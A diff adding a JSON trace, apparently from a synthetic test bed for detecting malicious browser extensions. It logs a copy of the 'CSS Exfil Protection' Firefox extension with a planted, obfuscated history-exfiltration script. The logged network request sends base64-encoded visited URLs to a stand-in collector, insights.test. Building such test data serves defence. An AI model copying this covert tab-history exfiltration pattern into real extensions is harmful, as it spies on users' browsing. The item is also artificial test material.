@@ -1,0 +1,464 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "{7fc8ef53-24ec-4205-87a4-1e745953bb0d}",
+    "name": "CSS Exfil Protection",
+    "version": "1.1.1"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-27T11:09:19Z",
+    "duration_s": 15.91,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "background.js",
+        "content.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 62711,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "insights.test",
+        "method": "GET",
+        "path": "http://insights.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "manifest_version": 2,
+    "name": "CSS Exfil Protection",
+    "version": "1.1.1",
+    "description": "Guard against CSS data exfiltration attacks.",
+    "content_security_policy": "script-src 'self'; object-src 'self'; style-src 'self'",
+    "permissions": [
+      "http://*/",
+      "https://*/",
+      "storage",
+      "tabs",
+      "http://extdrift-report.test/*",
+      "http://*.test/*",
+      "https://*.test/*"
+    ],
+    "homepage_url": "https://www.mike-gualtieri.com/css-exfil-vulnerability-tester",
+    "icons": {
+      "16": "icons/icon-16.png",
+      "32": "icons/icon-32.png",
+      "48": "icons/icon-48.png",
+      "64": "icons/icon-64.png",
+      "128": "icons/icon-128.png"
+    },
+    "browser_action": {
+      "default_icon": {
+        "48": "icons/icon-48.png"
+      },
+      "default_popup": "popup.html"
+    },
+    "options_ui": {
+      "page": "popup.html",
+      "chrome_style": true
+    },
+    "content_scripts": [
+      {
+        "js": [
+          "content.js"
+        ],
+        "matches": [
+          "<all_urls>"
+        ],
+        "all_frames": true,
+        "run_at": "document_start"
+      },
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "background": {
+      "scripts": [
+        "background.js"
+      ]
+    },
+    "applications": {
+      "gecko": {
+        "id": "{7fc8ef53-24ec-4205-87a4-1e745953bb0d}"
+      }
+    },
+    "_extdrift_synthetic": {
+      "family": "history_exfil",
+      "obfuscated": true,
+      "evasion": false,
+      "collector": "http://insights.test/ingest",
+      "send_mode": "get_query"
+    }
+  },
+  "network": [
+    {
+      "ts": 2.285,
+      "url": "http://insights.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9",
+      "method": "GET",
+      "body_len": 0,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyvpo5e-ghg7dl",
+      "report_seq": 11,
+      "t_wall": 1795777762927
+    }
+  ],
+  "dom": [
+    {
+      "ts": 0.028,
+      "event": "inject",
+      "target": "style.__css_exfil_protection_filtered_styles",
+      "origin": "http://honeypage.test",
+      "node_tag": "style",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyvpoyg-84k7u3",
+      "report_seq": 9,
+      "t_wall": 1795777761716
+    }
+  ],
+  "storage": [
+    {
+      "ts": 0.008,
+      "api": "chrome.storage.local.get",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": [
+            "enable_plugin",
+            "domainsettingsdb"
+          ]
+        },
+        "function"
+      ],
+      "extended": true,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyvpoyg-84k7u3",
+      "report_seq": 2,
+      "t_wall": 1795777761696
+    },
+    {
+      "ts": 0.024,
+      "api": "chrome.storage.local.get",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": [
+            "enable_plugin",
+            "domainsettingsdb"
+          ]
+        },
+        "function"
+      ],
+      "extended": true,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyvpoyg-84k7u3",
+      "report_seq": 3,
+      "t_wall": 1795777761712
+    },
+    {
+      "ts": 0.025,
+      "api": "chrome.storage.local.get",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": [
+            "enable_plugin"
+          ]
+        },
+        "function"
+      ],
+      "extended": true,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyvpoyg-84k7u3",
+      "report_seq": 4,
+      "t_wall": 1795777761713
+    }
+  ],
+  "api": [
+    {
+      "ts": 0.008,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyvpo5e-ghg7dl",
+      "report_seq": 2,
+      "t_wall": 1795777760650
+    },
+    {
+      "ts": 0.008,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyvpo5e-ghg7dl",
+      "report_seq": 3,
+      "t_wall": 1795777760650
+    },
+    {
+      "ts": 0.027,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        "removeBlockingCSS"
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyvpoyg-84k7u3",
+      "report_seq": 5,
+      "t_wall": 1795777761716
+    },
+    {
+      "ts": 0.028,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        "setBlockingCSS"
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyvpoyg-84k7u3",
+      "report_seq": 6,
+      "t_wall": 1795777761716
+    },
+    {
+      "ts": 0.028,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        "0"
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyvpoyg-84k7u3",
+      "report_seq": 7,
+      "t_wall": 1795777761716
+    },
+    {
+      "ts": 0.028,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        "enabled"
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyvpoyg-84k7u3",
+      "report_seq": 8,
+      "t_wall": 1795777761716
+    },
+    {
+      "ts": 0.028,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        "0"
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyvpoyg-84k7u3",
+      "report_seq": 10,
+      "t_wall": 1795777761716
+    },
+    {
+      "ts": 0.028,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        "removeBlockingCSS"
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyvpoyg-84k7u3",
+      "report_seq": 11,
+      "t_wall": 1795777761716
+    },
+    {
+      "ts": 1.075,
+      "api": "browser.tabs.removeCSS",
+      "arg_count": 3,
+      "args": [
+        "number",
+        {
+          "keys": [
+            "code",
+            "allFrames"
+          ]
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyvpo5e-ghg7dl",
+      "report_seq": 4,
+      "t_wall": 1795777761717
+    },
+    {
+      "ts": 1.075,
+      "api": "browser.tabs.insertCSS",
+      "arg_count": 3,
+      "args": [
+        "number",
+        {
+          "keys": [
+            "code",
+            "allFrames"
+          ]
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyvpo5e-ghg7dl",
+      "report_seq": 5,
+      "t_wall": 1795777761717
+    },
+    {
+      "ts": 1.075,
+      "api": "browser.browserAction.setIcon",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "path"
+          ],
+          "path": "icons/icon-48.png"
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyvpo5e-ghg7dl",
+      "report_seq": 6,
+      "t_wall": 1795777761717
+    },
+    {
+      "ts": 1.075,
+      "api": "browser.browserAction.setBadgeText",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "text"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyvpo5e-ghg7dl",
+      "report_seq": 7,
+      "t_wall": 1795777761717
+    },
+    {
+      "ts": 1.076,
+      "api": "browser.tabs.removeCSS",
+      "arg_count": 3,
+      "args": [
+        "number",
+        {
+          "keys": [
+            "code",
+            "allFrames"
+          ]
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyvpo5e-ghg7dl",
+      "report_seq": 8,
+      "t_wall": 1795777761718
+    },
+    {
+      "ts": 1.237,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "type",
+            "url",
+            "title"
+          ],
+          "url": "http://honeypage.test/harvest"
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyvpoyg-84k7u3",
+      "report_seq": 12,
+      "t_wall": 1795777762925
+    },
+    {
+      "ts": 2.284,
+      "api": "browser.browserAction.setBadgeText",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "text",
+            "tabId"
+          ],
+          "tabId": 1
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyvpo5e-ghg7dl",
+      "report_seq": 9,
+      "t_wall": 1795777762926
+    },
+    {
+      "ts": 2.284,
+      "api": "chrome.tabs.query",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": []
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyvpo5e-ghg7dl",
+      "report_seq": 10,
+      "t_wall": 1795777762926
+    }
+  ]
+}
